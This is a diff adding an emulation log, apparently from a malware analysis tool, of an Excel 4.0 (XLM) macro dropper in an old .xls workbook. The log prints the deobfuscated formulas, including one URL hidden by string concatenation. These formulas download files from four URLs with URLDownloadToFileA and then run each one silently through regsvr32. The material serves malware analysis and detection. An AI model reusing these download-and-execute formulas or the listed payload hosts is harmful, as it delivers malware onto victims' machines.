@@ -1,0 +1,26 @@
+DOC:document                                     , Load              , opened Excel 97-2003 workbook (.xls); container: CFB compound file
+DOC:document                                     , Load              , XLM workbook loaded; entry point: KBRSBTL!J1
+DOC:document                                     , EmulationFlow     , XLM flow: exact; entrypoint: KBRSBTL!J1
+XLM:J12                                          , FullEvaluation    , FORMULA("=CALL(""urlmon"",""URLDownloadToFileA"",""JJCCBB"",0,""https://m-ainsurance.com/wp-admin/ORiPBStKNOnIV/"",""..\udh1.ocx"",0,0)",J15)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"https://m-ainsurance.com/wp-admin/ORiPBStKNOnIV/","..\udh1.ocx",0,0) -> 0 [PartialEvaluation]
+XLM:J12                                          , FullEvaluation    , FORMULA("=EXEC(""C:\Windows\System32\regsvr32.exe /S ..\udh1.ocx"")",J17)
+XLM:J12                                          , FullEvaluation    , FORMULA("=CALL(""urlmon"",""URLDownloadToFileA"",""JJCCBB"",0,""https://www.thegoodneighbourapp.com/cgi-bin/h4/"",""..\udh2.ocx"",0,0)",J19)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"https://www.thegoodneighbourapp.com/cgi-bin/h4/","..\udh2.ocx",0,0) -> 0 [PartialEvaluation]
+XLM:J12                                          , FullEvaluation    , FORMULA("=EXEC(""C:\Windows\System32\regsvr32.exe /S ..\udh2.ocx"")",J21)
+XLM:J12                                          , FullEvaluation    , FORMULA("=CALL(""urlmon"",""URLDownloadToFileA"",""JJCCBB"",0,""http://starluckycentre.com/data_wi""&""nn""&""in""&""g/N""&""gm""&""BH""&""48""&""GC""&""zo""&""vE""&""IA""&""gJ""&""Y/"",""..\udh3.ocx"",0,0)",J23)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"http://starluckycentre.com/data_winning/NgmBH48GCzovEIAgJY/","..\udh3.ocx",0,0) -> 0 [PartialEvaluation]
+XLM:J12                                          , FullEvaluation    , FORMULA("=EXEC(""C:\Windows\System32\regsvr32.exe /S ..\udh3.ocx"")",J25)
+XLM:J12                                          , FullEvaluation    , FORMULA("=CALL(""urlmon"",""URLDownloadToFileA"",""JJCCBB"",0,""http://www.dploy.nl/css/XLxbVjAta7vVC/"",""..\udh4.ocx"",0,0)",J27)
+WINRT                                            , CallDLL           , urlmon.URLDownloadToFileA(0,"http://www.dploy.nl/css/XLxbVjAta7vVC/","..\udh4.ocx",0,0) -> 0 [PartialEvaluation]
+XLM:J12                                          , FullEvaluation    , FORMULA("=EXEC(""C:\Windows\System32\regsvr32.exe /S ..\udh4.ocx"")",J29)
+XLM:J12                                          , FullEvaluation    , FORMULA("RETURN()",J49)
+XLM:J12                                          , FullEvaluation    , false
+XLM:J15                                          , HostAction        , CALL("urlmon","URLDownloadToFileA","JJCCBB",0,"https://m-ainsurance.com/wp-admin/ORiPBStKNOnIV/","..\udh1.ocx",0,0)
+XLM:J17                                          , HostAction        , EXEC("C:\Windows\System32\regsvr32.exe /S ..\udh1.ocx")
+XLM:J19                                          , HostAction        , CALL("urlmon","URLDownloadToFileA","JJCCBB",0,"https://www.thegoodneighbourapp.com/cgi-bin/h4/","..\udh2.ocx",0,0)
+XLM:J21                                          , HostAction        , EXEC("C:\Windows\System32\regsvr32.exe /S ..\udh2.ocx")
+XLM:J23                                          , HostAction        , CALL("urlmon","URLDownloadToFileA","JJCCBB",0,"http://starluckycentre.com/data_winning/NgmBH48GCzovEIAgJY/","..\udh3.ocx",0,0)
+XLM:J25                                          , HostAction        , EXEC("C:\Windows\System32\regsvr32.exe /S ..\udh3.ocx")
+XLM:J27                                          , HostAction        , CALL("urlmon","URLDownloadToFileA","JJCCBB",0,"http://www.dploy.nl/css/XLxbVjAta7vVC/","..\udh4.ocx",0,0)
+XLM:J29                                          , HostAction        , EXEC("C:\Windows\System32\regsvr32.exe /S ..\udh4.ocx")
+XLM:J49                                          , FullEvaluation    , RETURN()
